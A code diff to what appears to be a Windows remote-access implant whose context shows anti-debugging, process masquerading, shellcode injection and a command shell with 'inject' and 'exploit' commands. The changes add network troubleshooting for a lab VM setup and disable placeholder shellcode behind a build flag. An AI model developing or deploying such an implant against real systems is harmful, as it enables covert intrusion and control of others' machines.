@@ -235,6 +235,43 @@ static int CheckDebugger(void)
     return 0;
 }
 
+/* Diagnostics for connect failures: print this machine's IPv4 addresses and
+ * report whether the target matches one of them (i.e. the agent is talking
+ * to itself, which is the classic NAT-VM configuration mistake). */
+static int ReportLocalIPv4(const char *target)
+{
+    char name[256];
+    struct addrinfo hints;
+    struct addrinfo *res = NULL;
+    struct addrinfo *p;
+    char buf[INET_ADDRSTRLEN];
+    int matches = 0;
+
+    if (gethostname(name, (int)sizeof(name)) != 0) {
+        return 0;
+    }
+    memset(&hints, 0, sizeof(hints));
+    hints.ai_family = AF_INET;
+    hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo(name, NULL, &hints, &res) != 0 || !res) {
+        return 0;
+    }
+
+    fprintf(stderr, "    this machine's IPv4 addresses:");
+    for (p = res; p; p = p->ai_next) {
+        struct sockaddr_in *sin = (struct sockaddr_in *)p->ai_addr;
+        if (p->ai_addr && inet_ntop(AF_INET, &sin->sin_addr, buf, sizeof(buf))) {
+            fprintf(stderr, " %s", buf);
+            if (strcmp(buf, target) == 0) {
+                matches = 1;
+            }
+        }
+    }
+    fprintf(stderr, "\n");
+    freeaddrinfo(res);
+    return matches;
+}
+
 static void ProcessMasquerade(void)
 {
     char fakePath[MAX_PATH];
@@ -333,6 +370,15 @@ typedef NTSTATUS (NTAPI *pfnNtAllocateVirtualMemory)(
 
 static int ExecuteEncryptedShellcode(void)
 {
+#ifndef BHO_ENABLE_DEMO_PAYLOAD
+    /* The bundled "encrypted_payload" is a 32-byte placeholder, not machine
+     * code for this architecture. Running it in a thread raises an
+     * unhandled exception that takes the whole agent down, which the
+     * controller reports as "Connection lost". Do not execute it. Rebuild
+     * with -DBHO_ENABLE_DEMO_PAYLOAD only after replacing the bytes with a
+     * payload you are authorized to run. */
+    return 0;
+#else
     /* Demo payload only: these bytes are not a working shellcode. Replace
      * with a payload you are authorized to run. */
     static const unsigned char encrypted_payload[] = {
@@ -389,6 +435,7 @@ static int ExecuteEncryptedShellcode(void)
         VirtualFree(exec_mem, 0, MEM_RELEASE);
     }
     return 1;
+#endif
 }
 
 /* ---- injection stub ------------------------------------------------------ */
@@ -453,7 +500,7 @@ static void AdvancedShell(void)
         } else if (strcmp(cmd, "inject") == 0) {
             send_response(ExecuteEncryptedShellcode()
                               ? "shellcode executed\n"
-                              : "shellcode execution failed\n");
+                              : "no shellcode payload configured\n");
         } else if (strcmp(cmd, "exploit") == 0) {
             ChainExploits();
         } else if (strcmp(cmd, "stealth") == 0) {
@@ -642,6 +689,22 @@ int main(int argc, char **argv)
         if (!connected) {
             fprintf(stderr, "[-] connect to %s:%u failed (WSA error %d)\n",
                     host, (unsigned)port, lastError);
+            if (lastError == WSAECONNREFUSED) {
+                fprintf(stderr,
+                        "    connection refused: the host answered, but nothing is\n"
+                        "    listening on port %u (or a firewall rejected it).\n"
+                        "    Start the controller on the Linux VM (./build/server %u)\n"
+                        "    and confirm %s is that VM's address, not this one's.\n",
+                        (unsigned)port, (unsigned)port, host);
+            }
+            if (ReportLocalIPv4(host)) {
+                fprintf(stderr,
+                        "    WARNING: %s is one of THIS machine's own addresses -\n"
+                        "    the agent is connecting to itself. Use the Linux VM's\n"
+                        "    address instead (VMs on separate plain NAT networks\n"
+                        "    cannot reach each other; put both on one NAT Network).\n",
+                        host);
+            }
             WSACleanup();
             return 1;
         }
